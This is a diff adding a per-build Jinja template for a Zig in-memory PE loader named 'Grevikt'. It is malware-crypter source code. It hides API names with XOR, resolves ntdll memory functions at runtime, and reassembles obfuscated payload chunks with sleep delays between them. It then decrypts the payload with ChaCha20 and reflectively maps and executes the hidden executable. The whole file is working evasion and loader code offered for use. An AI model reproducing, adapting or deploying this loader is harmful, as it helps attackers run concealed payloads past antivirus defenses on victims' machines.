@@ -1,0 +1,414 @@
+// Grevikt Zig PE Loader — per-build generated
+
+pub fn panic(_: []const u8, _: ?*@import("std").builtin.StackTrace, _: ?usize) noreturn {
+    ExitProcess(1);
+}
+
+// ── Windows primitives ────────────────────────────────────────────────────────
+const BOOL     = i32;
+const DWORD    = u32;
+const WORD     = u16;
+const BYTE     = u8;
+const HANDLE   = *anyopaque;
+const NTSTATUS = i32;
+// (HANDLE)-1: current-process pseudo-handle
+const SELF: HANDLE = @ptrFromInt(~@as(usize, 0));
+
+// ── Minimal static IAT ───────────────────────────────────────────────────────
+extern "kernel32" fn LoadLibraryA(n: [*:0]const BYTE) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn GetProcAddress(m: *anyopaque, n: [*:0]const BYTE) callconv(.winapi) ?*anyopaque;
+extern "kernel32" fn ExitProcess(c: DWORD) callconv(.winapi) noreturn;
+extern "kernel32" fn Sleep(ms: DWORD) callconv(.winapi) void;
+
+// ── Runtime-resolved function pointers (not in static IAT) ──────────────────
+var {{ sym.p_navm }}: ?*const fn(HANDLE, *?*anyopaque, usize, *usize, DWORD, DWORD) callconv(.winapi) NTSTATUS = null;
+var {{ sym.p_npvm }}: ?*const fn(HANDLE, *?*anyopaque, *usize, DWORD, *DWORD) callconv(.winapi) NTSTATUS = null;
+var {{ sym.p_fic }}:  ?*const fn(HANDLE, ?*const anyopaque, usize) callconv(.winapi) BOOL = null;
+var {{ sym.p_raft }}: ?*const fn(*const anyopaque, DWORD, u64) callconv(.winapi) BOOL = null;
+
+// ── String XOR decode key ─────────────────────────────────────────────────────
+const {{ sym.v_str_xk }}: [16]BYTE = .{
+{{ str_xor_key_zig }}
+};
+
+// ── XOR-encoded API name strings ──────────────────────────────────────────────
+const {{ sym.es_ntalloc }}:   [{{ enc_str_lens.nt_alloc_vm }}]BYTE = .{
+{{ enc_strings_zig.nt_alloc_vm }}
+};
+const {{ sym.es_ntprotect }}: [{{ enc_str_lens.nt_protect_vm }}]BYTE = .{
+{{ enc_strings_zig.nt_protect_vm }}
+};
+const {{ sym.es_fic }}:       [{{ enc_str_lens.flush_icache }}]BYTE = .{
+{{ enc_strings_zig.flush_icache }}
+};
+const {{ sym.es_raft }}:      [{{ enc_str_lens.rtl_add_ft }}]BYTE = .{
+{{ enc_strings_zig.rtl_add_ft }}
+};
+const {{ sym.es_k32dll }}:    [{{ enc_str_lens.kernel32_dll }}]BYTE = .{
+{{ enc_strings_zig.kernel32_dll }}
+};
+const {{ sym.es_ntdll }}:     [{{ enc_str_lens.ntdll_dll }}]BYTE = .{
+{{ enc_strings_zig.ntdll_dll }}
+};
+const {{ sym.es_inv_scatter }}: [256]BYTE = .{
+{{ enc_strings_zig.inv_scatter }}
+};
+
+// ── Obfuscated ChaCha20 sigma ─────────────────────────────────────────────────
+const {{ sym.var_sigma_x }}: [4]u32 = .{ {{ sigma_xored[0] }}, {{ sigma_xored[1] }}, {{ sigma_xored[2] }}, {{ sigma_xored[3] }} };
+const {{ sym.var_sigma_k }}: [4]u32 = .{ {{ sigma_key[0] }}, {{ sigma_key[1] }}, {{ sigma_key[2] }}, {{ sigma_key[3] }} };
+
+// ── Obfuscated ChaCha20 key / nonce ──────────────────────────────────────────
+const {{ sym.var_chacha_key }}: [32]BYTE = .{
+{{ chacha_key_xored_zig }}
+};
+const {{ sym.var_chacha_key_mask }}: [32]BYTE = .{
+{{ key_mask_zig }}
+};
+const {{ sym.var_chacha_nonce }}: [12]BYTE = .{
+{{ chacha_nonce_xored_zig }}
+};
+const {{ sym.var_chacha_nonce_mask }}: [12]BYTE = .{
+{{ nonce_mask_zig }}
+};
+
+// ── Obfuscated PE magic masks (volatile-equiv: var) ───────────────────────────
+var {{ sym.var_mz_mask }}:  u16 = {{ mz_mask }};
+var {{ sym.var_pe_mask }}:  u32 = {{ pe_mask }};
+var {{ sym.var_dpa_mask }}: u32 = {{ dpa_mask }};
+
+// ── Payload chunks (XOR-obfuscated scatter data) ──────────────────────────────
+{% for i in range(payload_chunks_zig|length) %}
+const {{ sym.var_chunk_pfx }}{{ i }}: [{{ payload_chunks_zig[i].len_raw }}]BYTE = .{
+{{ payload_chunks_zig[i].data_zig }}
+};
+const {{ sym.var_chunk_kpfx }}{{ i }}: [8]BYTE = .{ {{ payload_chunks_zig[i].key_zig }} };
+{% endfor %}
+
+// ── Helpers: safe usize cast and unaligned word reads ────────────────────────
+inline fn us(v: anytype) usize { return @as(usize, @intCast(v)); }
+inline fn ru16(p: [*]const BYTE, o: usize) u16 { return @as(*align(1) const u16, @ptrCast(p + o)).*; }
+inline fn ru32(p: [*]const BYTE, o: usize) u32 { return @as(*align(1) const u32, @ptrCast(p + o)).*; }
+inline fn ru64(p: [*]const BYTE, o: usize) u64 { return @as(*align(1) const u64, @ptrCast(p + o)).*; }
+inline fn wu64(p: [*]BYTE, o: usize, v: u64) void { @as(*align(1) u64, @ptrCast(p + o)).* = v; }
+inline fn wu32(p: [*]BYTE, o: usize, v: u32) void { @as(*align(1) u32, @ptrCast(p + o)).* = v; }
+
+// ── XOR-decode string into caller-provided buffer ─────────────────────────────
+fn {{ sym.fn_xor_decode }}(buf: []BYTE, enc: []const BYTE) void {
+    for (buf, enc, 0..) |*d, e, i| d.* = e ^ {{ sym.v_str_xk }}[i % 16];
+}
+
+// ── Resolve runtime function pointers from ntdll / kernel32 ──────────────────
+fn {{ sym.fn_resolve }}() void {
+    var nm_k32:  [{{ enc_str_lens.kernel32_dll }}]BYTE = undefined;
+    var nm_ntdl: [{{ enc_str_lens.ntdll_dll }}]BYTE   = undefined;
+    {{ sym.fn_xor_decode }}(&nm_k32,  &{{ sym.es_k32dll }});
+    {{ sym.fn_xor_decode }}(&nm_ntdl, &{{ sym.es_ntdll }});
+    const hk32   = LoadLibraryA(@ptrCast(&nm_k32))  orelse return;
+    const hntdll = LoadLibraryA(@ptrCast(&nm_ntdl)) orelse return;
+
+    var nm_na: [{{ enc_str_lens.nt_alloc_vm }}]BYTE   = undefined;
+    var nm_np: [{{ enc_str_lens.nt_protect_vm }}]BYTE = undefined;
+    var nm_fi: [{{ enc_str_lens.flush_icache }}]BYTE  = undefined;
+    var nm_rf: [{{ enc_str_lens.rtl_add_ft }}]BYTE    = undefined;
+    {{ sym.fn_xor_decode }}(&nm_na, &{{ sym.es_ntalloc }});
+    {{ sym.fn_xor_decode }}(&nm_np, &{{ sym.es_ntprotect }});
+    {{ sym.fn_xor_decode }}(&nm_fi, &{{ sym.es_fic }});
+    {{ sym.fn_xor_decode }}(&nm_rf, &{{ sym.es_raft }});
+
+    {{ sym.p_navm }} = @ptrCast(GetProcAddress(hntdll, @ptrCast(&nm_na)));
+    {{ sym.p_npvm }} = @ptrCast(GetProcAddress(hntdll, @ptrCast(&nm_np)));
+    {{ sym.p_fic  }} = @ptrCast(GetProcAddress(hk32,   @ptrCast(&nm_fi)));
+    {{ sym.p_raft }} = @ptrCast(GetProcAddress(hk32,   @ptrCast(&nm_rf)));
+}
+
+// ── ChaCha20 block stream cipher (RFC 8439 IETF variant) ─────────────────────
+fn {{ sym.fn_chacha }}(key: *const [32]BYTE, nonce: *const [12]BYTE, buf: [*]BYTE, len: usize) void {
+    var sigma: [4]u32 = undefined;
+    for (&sigma, {{ sym.var_sigma_x }}, {{ sym.var_sigma_k }}) |*s, x, k| s.* = x ^ k;
+
+    const QR = struct {
+        inline fn run(a: *u32, b: *u32, c: *u32, d: *u32) void {
+            a.* +%= b.*; d.* ^= a.*; d.* = (d.* << 16) | (d.* >> 16);
+            c.* +%= d.*; b.* ^= c.*; b.* = (b.* << 12) | (b.* >> 20);
+            a.* +%= b.*; d.* ^= a.*; d.* = (d.* <<  8) | (d.* >> 24);
+            c.* +%= d.*; b.* ^= c.*; b.* = (b.* <<  7) | (b.* >> 25);
+        }
+    };
+
+    var counter: u32 = 0;
+    var off: usize = 0;
+    while (off < len) {
+        const st: [16]u32 = .{
+            sigma[0], sigma[1], sigma[2], sigma[3],
+            @as(u32,key[0])|(@as(u32,key[1])<<8)|(@as(u32,key[2])<<16)|(@as(u32,key[3])<<24),
+            @as(u32,key[4])|(@as(u32,key[5])<<8)|(@as(u32,key[6])<<16)|(@as(u32,key[7])<<24),
+            @as(u32,key[8])|(@as(u32,key[9])<<8)|(@as(u32,key[10])<<16)|(@as(u32,key[11])<<24),
+            @as(u32,key[12])|(@as(u32,key[13])<<8)|(@as(u32,key[14])<<16)|(@as(u32,key[15])<<24),
+            @as(u32,key[16])|(@as(u32,key[17])<<8)|(@as(u32,key[18])<<16)|(@as(u32,key[19])<<24),
+            @as(u32,key[20])|(@as(u32,key[21])<<8)|(@as(u32,key[22])<<16)|(@as(u32,key[23])<<24),
+            @as(u32,key[24])|(@as(u32,key[25])<<8)|(@as(u32,key[26])<<16)|(@as(u32,key[27])<<24),
+            @as(u32,key[28])|(@as(u32,key[29])<<8)|(@as(u32,key[30])<<16)|(@as(u32,key[31])<<24),
+            counter,
+            @as(u32,nonce[0])|(@as(u32,nonce[1])<<8)|(@as(u32,nonce[2])<<16)|(@as(u32,nonce[3])<<24),
+            @as(u32,nonce[4])|(@as(u32,nonce[5])<<8)|(@as(u32,nonce[6])<<16)|(@as(u32,nonce[7])<<24),
+            @as(u32,nonce[8])|(@as(u32,nonce[9])<<8)|(@as(u32,nonce[10])<<16)|(@as(u32,nonce[11])<<24),
+        };
+        var ws = st;
+        var r: usize = 0;
+        while (r < 10) : (r += 1) {
+            QR.run(&ws[0],&ws[4],&ws[8], &ws[12]);
+            QR.run(&ws[1],&ws[5],&ws[9], &ws[13]);
+            QR.run(&ws[2],&ws[6],&ws[10],&ws[14]);
+            QR.run(&ws[3],&ws[7],&ws[11],&ws[15]);
+            QR.run(&ws[0],&ws[5],&ws[10],&ws[15]);
+            QR.run(&ws[1],&ws[6],&ws[11],&ws[12]);
+            QR.run(&ws[2],&ws[7],&ws[8], &ws[13]);
+            QR.run(&ws[3],&ws[4],&ws[9], &ws[14]);
+        }
+        for (&ws, st) |*w, s| w.* +%= s;
+        const n = @min(64, len - off);
+        var bi: usize = 0;
+        while (bi < n) : (bi += 1) {
+            buf[off + bi] ^= @truncate(ws[bi / 4] >> @intCast((bi % 4) * 8));
+        }
+        off += 64;
+        counter +%= 1;
+    }
+}
+
+// ── PE loader: map, relocate, fill IAT, protect, execute ─────────────────────
+fn {{ sym.fn_load_pe }}(pd: [*]const BYTE, ps: usize) void {
+    _ = ps;
+
+    // Validate MZ / PE signatures (obfuscated values)
+    if (ru16(pd, 0) != @as(u16, @truncate({{ mz_xored }} ^ @as(u32, {{ sym.var_mz_mask }}))))
+        return;
+    const lfanew: usize = us(ru32(pd, 0x3C));
+    const nth: [*]const BYTE = pd + lfanew;
+    if (ru32(nth, 0) != ({{ pe_xored }} ^ {{ sym.var_pe_mask }})) return;
+
+    const num_sec: usize = us(ru16(nth, 0x06));
+    const opt_sz:  usize = us(ru16(nth, 0x14));
+    const img_sz:  usize = us(ru32(nth, 0x18 + 0x38));
+    const hdr_sz:  usize = us(ru32(nth, 0x18 + 0x3C));
+    const img_base: u64  = ru64(nth, 0x18 + 0x18);
+    const ep_rva:  usize = us(ru32(nth, 0x18 + 0x10));
+    const file_ch: u16   = ru16(nth, 0x16);
+    const sec_off: usize = lfanew + 4 + 20 + opt_sz; // → first section header in pd
+
+    // Allocate image — prefer preferred ImageBase, fall back to anywhere
+    const navm = {{ sym.p_navm }} orelse return;
+    var isz: usize = img_sz;
+    var bv: ?*anyopaque = @ptrFromInt(us(img_base));
+    if (navm(SELF, &bv, 0, &isz, 0x3000, 0x04) != 0) {
+        bv  = null;
+        isz = img_sz;
+        if (navm(SELF, &bv, 0, &isz, 0x3000, 0x04) != 0) return;
+    }
+    const base: [*]BYTE = @ptrCast(bv);
+    const actual_base: u64 = @intFromPtr(base);
+
+    // Copy PE headers
+    @memcpy(base[0..hdr_sz], pd[0..hdr_sz]);
+
+    // Copy sections
+    var si: usize = 0;
+    while (si < num_sec) : (si += 1) {
+        const sh: [*]const BYTE = pd + sec_off + si * 0x28;
+        const rs: usize = us(ru32(sh, 0x10)); // SizeOfRawData
+        const rp: usize = us(ru32(sh, 0x14)); // PointerToRawData
+        const vr: usize = us(ru32(sh, 0x0C)); // VirtualAddress
+        if (rs > 0) @memcpy(base[vr .. vr + rs], pd[rp .. rp + rs]);
+    }
+
+    // Base relocations
+    const new_nth: [*]BYTE = base + lfanew;
+    const delta: i64 = @bitCast(actual_base -% img_base);
+    if (delta != 0) {
+        const rel_rva: usize = us(ru32(new_nth, 0x18 + 0x70 + 0x28));
+        const rel_sz:  usize = us(ru32(new_nth, 0x18 + 0x70 + 0x2C));
+        if (rel_sz > 0) {
+            var rp: usize = rel_rva;
+            const rend: usize = rel_rva + rel_sz;
+            while (rp < rend) {
+                const blk_va:  u32 = ru32(base, rp);
+                const blk_sz:  u32 = ru32(base, rp + 4);
+                if (blk_sz < 8 or blk_va == 0) break;
+                const ecnt: usize = us((blk_sz - 8) / 2);
+                var ei: usize = 0;
+                while (ei < ecnt) : (ei += 1) {
+                    const ent: u16  = ru16(base, rp + 8 + ei * 2);
+                    const etype: u4 = @truncate(ent >> 12);
+                    const eoff: u32 = @as(u32, ent & 0x0FFF);
+                    const trva: usize = us(blk_va) + us(eoff);
+                    if (etype == 10) { // DIR64
+                        const old: u64 = ru64(base, trva);
+                        wu64(base, trva, @bitCast(@as(i64, @bitCast(old)) +% delta));
+                    } else if (etype == 3) { // HIGHLOW
+                        const old: u32 = ru32(base, trva);
+                        wu32(base, trva, @truncate(@as(u64, old) +% @as(u64, @bitCast(@as(i64, delta)))));
+                    }
+                }
+                rp += us(blk_sz);
+            }
+        }
+    }
+
+    // Fill IAT — LoadLibraryA + GetProcAddress handles PE-forwarded exports
+    const imp_rva: usize = us(ru32(new_nth, 0x18 + 0x70 + 0x08));
+    const imp_sz:  usize = us(ru32(new_nth, 0x18 + 0x70 + 0x0C));
+    if (imp_sz > 0) {
+        var di: usize = 0;
+        while (ru32(base, imp_rva + di + 0x0C) != 0) { // IID.Name != 0
+            const dll_rva: usize  = us(ru32(base, imp_rva + di + 0x0C));
+            const dll_name: [*:0]const BYTE = @ptrCast(base + dll_rva);
+            const hD = LoadLibraryA(dll_name);
+            if (hD != null) {
+                const oft_rva_raw: u32 = ru32(base, imp_rva + di);
+                const oft_rva: usize = us(if (oft_rva_raw != 0) oft_rva_raw else ru32(base, imp_rva + di + 0x10));
+                const  ft_rva: usize = us(ru32(base, imp_rva + di + 0x10));
+                var ti: usize = 0;
+                while (true) {
+                    const thunk: u64 = ru64(base, oft_rva + ti * 8);
+                    if (thunk == 0) break;
+                    const func: ?*anyopaque = if ((thunk >> 63) != 0) blk: {
+                        break :blk GetProcAddress(hD.?, @ptrFromInt(us(thunk & 0xFFFF)));
+                    } else blk: {
+                        // skip 2-byte hint
+                        const ibn: [*:0]const BYTE = @ptrCast(base + us(thunk & 0x7FFF_FFFF_FFFF_FFFF) + 2);
+                        break :blk GetProcAddress(hD.?, ibn);
+                    };
+                    wu64(base, ft_rva + ti * 8, if (func) |f| @intFromPtr(f) else 0);
+                    ti += 1;
+                }
+            }
+            di += 20; // sizeof(IMAGE_IMPORT_DESCRIPTOR)
+        }
+    }
+
+    // Update ImageBase in mapped headers
+    wu64(base, lfanew + 0x18 + 0x18, actual_base);
+
+    // Apply per-section memory protection
+    si = 0;
+    while (si < num_sec) : (si += 1) {
+        const sh: [*]const BYTE = new_nth + 4 + 20 + opt_sz + si * 0x28;
+        const ch:  u32   = ru32(sh, 0x24);
+        const vr:  usize = us(ru32(sh, 0x0C));
+        const vsz: usize = us(ru32(sh, 0x08));
+        const rsz: usize = us(ru32(sh, 0x10));
+        const prot: DWORD =
+            if ((ch & 0x20000000) != 0 and (ch & 0x80000000) != 0) @as(DWORD, 0x40)
+            else if ((ch & 0x20000000) != 0) @as(DWORD, 0x20)
+            else if ((ch & 0x80000000) != 0) @as(DWORD, 0x04)
+            else @as(DWORD, 0x02);
+        var sp: ?*anyopaque = @ptrFromInt(@intFromPtr(base) + vr);
+        var ss: usize = if (vsz != 0) vsz else rsz;
+        var op: DWORD = 0;
+        if ({{ sym.p_npvm }}) |npvm| _ = npvm(SELF, &sp, &ss, prot, &op);
+    }
+
+    // Protect headers read-only
+    var hp: ?*anyopaque = base;
+    var hs: usize = hdr_sz;
+    var ho: DWORD = 0;
+    if ({{ sym.p_npvm }}) |npvm| _ = npvm(SELF, &hp, &hs, 0x02, &ho);
+
+    // Flush instruction cache
+    if ({{ sym.p_fic }}) |fic| _ = fic(SELF, base, img_sz);
+
+    // Register exception handler table (x64 only)
+    const exc_rva: usize = us(ru32(new_nth, 0x18 + 0x70 + 0x18));
+    const exc_sz:  usize = us(ru32(new_nth, 0x18 + 0x70 + 0x1C));
+    if (exc_sz > 0) {
+        if ({{ sym.p_raft }}) |raft| {
+            _ = raft(@ptrCast(base + exc_rva), @intCast(exc_sz / 12), actual_base);
+        }
+    }
+
+    // TLS callbacks
+    const tls_rva: usize = us(ru32(new_nth, 0x18 + 0x70 + 0x48));
+    const tls_sz:  usize = us(ru32(new_nth, 0x18 + 0x70 + 0x4C));
+    if (tls_sz > 0) {
+        const dpa: DWORD = {{ dpa_xored }} ^ {{ sym.var_dpa_mask }};
+        const cb_arr_va: u64 = ru64(base, tls_rva + 0x18);
+        if (cb_arr_va != 0) {
+            var cb_ptr: [*]align(1) const u64 = @ptrFromInt(us(cb_arr_va));
+            while (cb_ptr[0] != 0) {
+                const cb_fn: *const fn(*anyopaque, DWORD, ?*anyopaque) callconv(.winapi) BOOL =
+                    @ptrFromInt(us(cb_ptr[0]));
+                _ = cb_fn(base, dpa, null);
+                cb_ptr += 1;
+            }
+        }
+    }
+
+    // Call entry point
+    const ep: *const anyopaque = @ptrFromInt(@intFromPtr(base) + ep_rva);
+    if ((file_ch & 0x2000) != 0) {
+        // DLL — DllMain(hInstance, DLL_PROCESS_ATTACH, NULL)
+        const dpa: DWORD = {{ dpa_xored }} ^ {{ sym.var_dpa_mask }};
+        const dm: *const fn(*anyopaque, DWORD, ?*anyopaque) callconv(.winapi) BOOL = @ptrCast(ep);
+        _ = dm(base, dpa, null);
+    } else {
+        const fn_ep: *const fn() callconv(.winapi) void = @ptrCast(ep);
+        fn_ep();
+    }
+}
+
+// ── Entry point ───────────────────────────────────────────────────────────────
+pub export fn WinMainCRTStartup() callconv(.winapi) noreturn {
+    {{ sym.fn_resolve }}();
+    const navm = {{ sym.p_navm }} orelse ExitProcess(1);
+
+    // Allocate scatter buffer and assemble obfuscated chunks
+    var ne_sz: usize = {{ total_ne_len }};
+    var ne_base: ?*anyopaque = null;
+    if (navm(SELF, &ne_base, 0, &ne_sz, 0x3000, 0x04) != 0) ExitProcess(1);
+    const ne_buf: [*]BYTE = @ptrCast(ne_base);
+
+    var off: usize = 0;
+{% for i in range(payload_chunks_zig|length) %}
+    {
+        const src = {{ sym.var_chunk_pfx }}{{ i }};
+        const kk  = {{ sym.var_chunk_kpfx }}{{ i }};
+        for (src, 0..) |b, j| ne_buf[off + j] = b ^ kk[j % 8];
+        off += src.len;
+    }
+{% if not loop.last %}
+    Sleep({{ loader_chunk_delay_ms }});
+{% endif %}
+{% endfor %}
+
+    // Decode inverse scatter lookup table
+    var inv_sc: [256]BYTE = undefined;
+    {{ sym.fn_xor_decode }}(&inv_sc, &{{ sym.es_inv_scatter }});
+
+    // Allocate ciphertext buffer and scatter-decode nibbles
+    var ct_sz: usize = {{ total_ct_len }};
+    var ct_base: ?*anyopaque = null;
+    if (navm(SELF, &ct_base, 0, &ct_sz, 0x3000, 0x04) != 0) ExitProcess(1);
+    const ct_buf: [*]BYTE = @ptrCast(ct_base);
+    {
+        const n: usize = {{ total_ne_len }} >> 1;
+        var i: usize = 0;
+        while (i < n) : (i += 1) {
+            ct_buf[i] = inv_sc[ne_buf[i * 2]] | (inv_sc[ne_buf[i * 2 + 1]] << 4);
+        }
+    }
+
+    // XOR-recover key and nonce
+    var key: [32]BYTE = undefined;
+    for (&key, {{ sym.var_chacha_key }}, {{ sym.var_chacha_key_mask }}) |*d, a, b| d.* = a ^ b;
+    var nonce: [12]BYTE = undefined;
+    for (&nonce, {{ sym.var_chacha_nonce }}, {{ sym.var_chacha_nonce_mask }}) |*d, a, b| d.* = a ^ b;
+
+    // ChaCha20 decrypt in-place
+    {{ sym.fn_chacha }}(&key, &nonce, ct_buf, {{ total_ct_len }});
+
+    // Map and execute the PE
+    {{ sym.fn_load_pe }}(ct_buf, {{ total_ct_len }});
+
+    ExitProcess(0);
+}
